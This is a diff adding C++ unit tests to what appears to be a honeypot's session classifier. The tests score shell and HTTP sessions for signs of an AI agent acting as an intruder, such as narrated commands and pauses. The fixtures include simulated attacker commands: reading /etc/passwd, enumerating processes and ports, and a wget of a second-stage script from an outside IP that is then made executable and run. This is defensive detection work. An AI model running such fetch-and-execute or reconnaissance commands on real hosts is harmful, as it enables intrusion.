@@ -221,4 +221,134 @@ TEST(Classifier, MissingGapsDoesNotCrash) {
     EXPECT_NO_THROW({ (void)classify_session(signals); });
 }
 
+// The agent compatible axis. The fixture is the simulated agent of
+// 18 December 2026: deliberate pauses, narrating commands, a long tail of
+// command lengths, no line editing. It stays unknown on the bot/human
+// axis, which is the point: the two questions are separate.
+TEST(AgentCompatibility, SimulatedAgentIsCompatibleAndStillUnknown) {
+    SessionSignals signals;
+    signals.command_count = 12;
+    signals.inter_command_gaps_ms = {
+        2800, 3400, 2300, 3600, 2900, 3100, 2600, 3300, 2400, 3500, 3000};
+    for (const char* line : {"whoami",
+                             "echo \"checking what is running here\"",
+                             "ps aux",
+                             "cat /etc/passwd",
+                             "# now look at the home directories",
+                             "ls -la /home/mdias",
+                             "systemctl status nginx --no-pager",
+                             "echo \"that unit looks wrong, checking the logs\"",
+                             "journalctl -u nginx --since today",
+                             "ss -tulpn",
+                             "find /var/log -name '*.log' -mtime -2",
+                             "history"}) {
+        signals.note_command(line, 1);
+    }
+
+    const auto result = classify_session(signals);
+    EXPECT_TRUE(result.agent_compatible) << result.agent_reason;
+    EXPECT_GE(result.agent_score, arapuca::enrich::kAgentCompatibleThreshold);
+    EXPECT_NE(std::string::npos, result.agent_reason.find("narrating"));
+}
+
+// A jittered script shares the deliberate pace and the clean input, and
+// nothing else. Pace alone must not earn the label.
+TEST(AgentCompatibility, JitteredScriptIsNotCompatible) {
+    SessionSignals signals;
+    signals.command_count = 8;
+    signals.inter_command_gaps_ms = {1400, 3200, 2100, 3900, 1700, 2800, 2400};
+    for (int i = 0; i < 8; ++i) {
+        signals.note_command("id; uname -a", 2);
+    }
+
+    const auto result = classify_session(signals);
+    EXPECT_FALSE(result.agent_compatible) << result.agent_reason;
+    EXPECT_LT(result.agent_score, arapuca::enrich::kAgentCompatibleThreshold);
+}
+
+// A person who narrates to themselves but corrects with the editor is a
+// person at a terminal; the label stays off.
+TEST(AgentCompatibility, LineEditingCapsTheScore) {
+    SessionSignals signals;
+    signals.command_count = 6;
+    signals.inter_command_gaps_ms = {2800, 3400, 2300, 3600, 2900};
+    signals.used_line_editing = true;
+    signals.note_command("# checking the thing I broke earlier today", 1);
+    signals.note_command("echo \"still looking at the same problem\"", 1);
+    signals.note_command("systemctl status nginx --no-pager", 1);
+    signals.note_command("journalctl -u nginx --since today", 1);
+    signals.note_command("ls -la /var/log/nginx/", 1);
+    signals.note_command("tail -n 50 /var/log/nginx/error.log", 1);
+
+    const auto result = classify_session(signals);
+    EXPECT_FALSE(result.agent_compatible) << result.agent_reason;
+    EXPECT_LE(result.agent_score, 0.40);
+}
+
+// Narration at machine speed is a script with comments, not a model
+// reading output between commands.
+TEST(AgentCompatibility, MachineSpeedCapsTheScore) {
+    SessionSignals signals;
+    signals.command_count = 6;
+    signals.inter_command_gaps_ms = {90, 110, 80, 120, 95};
+    signals.note_command("# first stage of the loader script here", 1);
+    signals.note_command("echo \"downloading the second stage now\"", 1);
+    signals.note_command("wget http://198.51.100.9/second-stage.sh", 1);
+    signals.note_command("chmod +x /tmp/second-stage.sh", 1);
+    signals.note_command("/tmp/second-stage.sh --quiet --force", 1);
+    signals.note_command("echo \"second stage finished, cleaning up\"", 1);
+
+    const auto result = classify_session(signals);
+    EXPECT_FALSE(result.agent_compatible) << result.agent_reason;
+    EXPECT_EQ(SessionClass::Bot, result.verdict);
+}
+
+TEST(AgentCompatibility, NoteCommandCountsShapeNotText) {
+    SessionSignals signals;
+    signals.note_command("id", 1);
+    signals.note_command("echo marker", 1);
+    signals.note_command("echo \"a phrase with spaces\"", 1);
+    signals.note_command("# a comment", 1);
+    signals.note_command("a; b && c", 3);
+    EXPECT_EQ(2U, signals.verbose_commands);
+    EXPECT_EQ(7U, signals.total_segments);
+    EXPECT_EQ(0U, signals.long_commands);
+    signals.note_command("find / -type f -name '*.conf' 2>/dev/null", 1);
+    EXPECT_EQ(1U, signals.long_commands);
+}
+
+TEST(HttpAgentCompatibility, AdaptiveEnumerationSwitchingUserAgents) {
+    arapuca::enrich::HttpSignals signals;
+    signals.requests = 7;
+    signals.distinct_user_agents = 3;
+    signals.distinct_paths = 6;
+    signals.tool_and_browser_user_agent = true;
+    signals.inter_request_gaps_ms = {2400, 3100, 2800, 3500, 2600, 3000};
+
+    const auto result = arapuca::enrich::http_agent_compatibility(signals);
+    EXPECT_TRUE(result.compatible) << result.reason;
+    EXPECT_NE(std::string::npos, result.reason.find("user agents"));
+}
+
+TEST(HttpAgentCompatibility, OneScannerOneUserAgentIsNotCompatible) {
+    arapuca::enrich::HttpSignals signals;
+    signals.requests = 40;
+    signals.distinct_user_agents = 1;
+    signals.distinct_paths = 38;
+    signals.inter_request_gaps_ms = {120, 90, 140, 110};
+
+    const auto result = arapuca::enrich::http_agent_compatibility(signals);
+    EXPECT_FALSE(result.compatible) << result.reason;
+}
+
+TEST(HttpAgentCompatibility, TooFewRequestsIsNotALabel) {
+    arapuca::enrich::HttpSignals signals;
+    signals.requests = 3;
+    signals.distinct_user_agents = 2;
+    signals.distinct_paths = 3;
+    signals.inter_request_gaps_ms = {2400, 3100};
+
+    EXPECT_FALSE(arapuca::enrich::http_agent_compatibility(signals).compatible);
+}
+
 }  // namespace
